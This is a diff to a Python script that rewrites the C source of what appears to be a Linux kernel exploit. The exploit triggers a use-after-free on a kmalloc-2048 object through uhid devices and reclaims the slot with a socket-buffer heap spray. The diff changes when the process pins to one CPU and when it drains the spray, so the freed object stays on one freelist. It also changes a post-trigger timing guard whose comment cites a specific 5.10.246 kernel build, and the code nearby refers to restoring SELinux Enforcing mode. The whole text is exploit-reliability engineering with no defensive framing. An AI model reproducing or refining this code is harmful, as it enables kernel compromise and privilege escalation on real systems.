@@ -2100,25 +2100,6 @@ static int direct_uaf_write_ex("""
         die("spawn_wait_child pipe block not found")
     text = text.replace(_sp_old, _sp_new)
 
-    # direct_uaf_write_ex: prepare the payload and drain previous skbs before
-    # freeing the target, then keep free->reclaim and the trigger on one CPU so
-    # the freshly freed kmalloc-2048 object stays on that CPU's freelist.
-    _du_decl_old = (
-        "    unsigned char *spray_buf = malloc(SPRAY_LEN);\n"
-        "    int fd_t = -1, fd_p = -1;\n"
-        "    int rc = -1;\n"
-    )
-    _du_decl_new = (
-        "    unsigned char *spray_buf = malloc(SPRAY_LEN);\n"
-        "    int fd_t = -1, fd_p = -1;\n"
-        "    int rc = -1;\n"
-        "    cpu_set_t saved_aff, one_aff;\n"
-        "    int pinned = 0;\n"
-    )
-    if text.count(_du_decl_old) != 1:
-        die("direct_uaf_write_ex declarations not found")
-    text = text.replace(_du_decl_old, _du_decl_new)
-
     # direct_uaf_write_ex: propagate spray/report failures instead of
     # silently reporting success.
     _du_old = (
@@ -2135,34 +2116,9 @@ static int direct_uaf_write_ex("""
         "    rc = 0;"
     )
     _du_new = (
+        "    uhid_destroy(fd_t);\n"
         "    build_direct_uaf(spray_buf, SPRAY_LEN, target, syn_zero);\n"
         "    spray_drain();\n"
-        "    if (sched_getaffinity(0, sizeof(saved_aff), &saved_aff) < 0) {\n"
-        "        perror(\"sched_getaffinity\");\n"
-        "        goto out;\n"
-        "    }\n"
-        "    {\n"
-        "        int cpu = sched_getcpu();\n"
-        "\n"
-        "        if (cpu < 0 || cpu >= CPU_SETSIZE ||\n"
-        "            !CPU_ISSET(cpu, &saved_aff)) {\n"
-        "            for (cpu = 0; cpu < CPU_SETSIZE; cpu++)\n"
-        "                if (CPU_ISSET(cpu, &saved_aff))\n"
-        "                    break;\n"
-        "        }\n"
-        "        if (cpu >= CPU_SETSIZE) {\n"
-        "            fprintf(stderr, \"[-] direct_uaf: empty CPU affinity mask\\n\");\n"
-        "            goto out;\n"
-        "        }\n"
-        "        CPU_ZERO(&one_aff);\n"
-        "        CPU_SET(cpu, &one_aff);\n"
-        "        if (sched_setaffinity(0, sizeof(one_aff), &one_aff) != 0) {\n"
-        "            perror(\"sched_setaffinity\");\n"
-        "            goto out;\n"
-        "        }\n"
-        "        pinned = 1;\n"
-        "    }\n"
-        "    uhid_destroy(fd_t);\n"
         "    if (spray_spread(spray_n, spread_ms, spray_buf) < 0)\n"
         "        goto out;\n"
         "    {\n"
@@ -2172,52 +2128,12 @@ static int direct_uaf_write_ex("""
         "            goto out;\n"
         "        g_uaf_trigger_ts_ms = now_ms();\n"
         "    }\n"
-        "    (void)sched_setaffinity(0, sizeof(saved_aff), &saved_aff);\n"
-        "    pinned = 0;\n"
         "    usleep(150000);\n"
         "    rc = 0;"
     )
     if text.count(_du_old) != 1:
         die("direct_uaf_write_ex block not found")
     text = text.replace(_du_old, _du_new)
-
-    _du_out_old = (
-        "out:\n"
-        "    if (fd_p >= 0) {\n"
-        "        uhid_destroy(fd_p);\n"
-        "        close(fd_p);\n"
-        "    }\n"
-        "    if (fd_t >= 0) {\n"
-        "        uhid_destroy(fd_t);\n"
-        "        close(fd_t);\n"
-        "    }\n"
-        "    free(spray_buf);\n"
-        "    return rc;\n"
-        "}\n"
-        "\n"
-        "static int direct_uaf_write("
-    )
-    _du_out_new = (
-        "out:\n"
-        "    if (pinned)\n"
-        "        (void)sched_setaffinity(0, sizeof(saved_aff), &saved_aff);\n"
-        "    if (fd_p >= 0) {\n"
-        "        uhid_destroy(fd_p);\n"
-        "        close(fd_p);\n"
-        "    }\n"
-        "    if (fd_t >= 0) {\n"
-        "        uhid_destroy(fd_t);\n"
-        "        close(fd_t);\n"
-        "    }\n"
-        "    free(spray_buf);\n"
-        "    return rc;\n"
-        "}\n"
-        "\n"
-        "static int direct_uaf_write("
-    )
-    if text.count(_du_out_old) != 1:
-        die("direct_uaf_write_ex out block not found")
-    text = text.replace(_du_out_old, _du_out_new)
 
     # child_final_stage: report Enforcing restore failures instead of
     # ignoring the write result.
@@ -3218,9 +3134,9 @@ static int pin_cpu_preferred(int pref, const cpu_set_t *allowed,
     if (avail <= 0)
         return -1;
     if (avail == 1) {
-        /* direct_uaf_write_ex pinned and read-back verified this exact CPU
-         * before freeing the target.  Keep every spray write on it and do
-         * not round-trip sched_setaffinity per chunk. */
+        /* Only one CPU is allowed in the process affinity mask.  Keep every
+         * spray write on it and do not round-trip sched_setaffinity per
+         * chunk. */
         for (long i = 0; i < n; i++) {
             int p = (int)(i % SPRAY_PAIRS);
             if (write(spray_fd[p][0], buf, SPRAY_LEN) != (ssize_t)SPRAY_LEN) {
@@ -3347,83 +3263,10 @@ static int pin_cpu_preferred(int pref, const cpu_set_t *allowed,
     ))
 
     _timing_edits.append((
-        "direct_uaf declaration",
-        r"""    int rc = -1;
-    cpu_set_t saved_aff, one_aff;
-    int pinned = 0;""",
-        r"""    int rc = -1;
-    cpu_set_t saved_aff;
-    int pinned = 0;""",
-    ))
-
-    _timing_edits.append((
-        "direct_uaf pin before drain + fallback",
-        r"""    build_direct_uaf(spray_buf, SPRAY_LEN, target, syn_zero);
-    spray_drain();
-    if (sched_getaffinity(0, sizeof(saved_aff), &saved_aff) < 0) {
-        perror("sched_getaffinity");
-        goto out;
-    }
-    {
-        int cpu = sched_getcpu();
-
-        if (cpu < 0 || cpu >= CPU_SETSIZE ||
-            !CPU_ISSET(cpu, &saved_aff)) {
-            for (cpu = 0; cpu < CPU_SETSIZE; cpu++)
-                if (CPU_ISSET(cpu, &saved_aff))
-                    break;
-        }
-        if (cpu >= CPU_SETSIZE) {
-            fprintf(stderr, "[-] direct_uaf: empty CPU affinity mask\n");
-            goto out;
-        }
-        CPU_ZERO(&one_aff);
-        CPU_SET(cpu, &one_aff);
-        if (sched_setaffinity(0, sizeof(one_aff), &one_aff) != 0) {
-            perror("sched_setaffinity");
-            goto out;
-        }
-        pinned = 1;
-    }
-    uhid_destroy(fd_t);""",
-        r"""    build_direct_uaf(spray_buf, SPRAY_LEN, target, syn_zero);
-    if (sched_getaffinity(0, sizeof(saved_aff), &saved_aff) < 0) {
-        perror("sched_getaffinity");
-        goto out;
-    }
-    {
-        int cpu = sched_getcpu();
-
-        if (cpu < 0 || cpu >= CPU_SETSIZE ||
-            !CPU_ISSET(cpu, &saved_aff)) {
-            for (cpu = 0; cpu < CPU_SETSIZE; cpu++)
-                if (CPU_ISSET(cpu, &saved_aff))
-                    break;
-        }
-        if (cpu >= CPU_SETSIZE) {
-            fprintf(stderr, "[-] direct_uaf: empty CPU affinity mask\n");
-            goto out;
-        }
-        pinned = 1;  /* any attempted pin is undone at out */
-        if (pin_cpu_preferred(cpu, &saved_aff, "uaf") < 0)
-            goto out;
-    }
-    /* Drain previous skbs after pinning, so previous frees, the target
-     * free, the reclaim writes and the trigger all sit on one verified
-     * CPU (same free->reclaim ordering, stronger locality). */
-    spray_drain();
-    uhid_destroy(fd_t);""",
-    ))
-
-    _timing_edits.append((
         "direct_uaf post-trigger guard",
-        r"""    (void)sched_setaffinity(0, sizeof(saved_aff), &saved_aff);
-    pinned = 0;
-    usleep(150000);
+        r"""    usleep(150000);
     rc = 0;""",
-        r"""    (void)sched_setaffinity(0, sizeof(saved_aff), &saved_aff);
-    pinned = 0;
-    /* diting 5.10.246 uhid_char_write calls hid_input_report()
+        r"""    /* diting 5.10.246 uhid_char_write calls hid_input_report()
      * synchronously (vmlinux disassembly), so the vals[] store has landed
      * before write() returns.  Keep one short sesame-style guard instead
      * of the old fixed 150 ms sleep before teardown. */
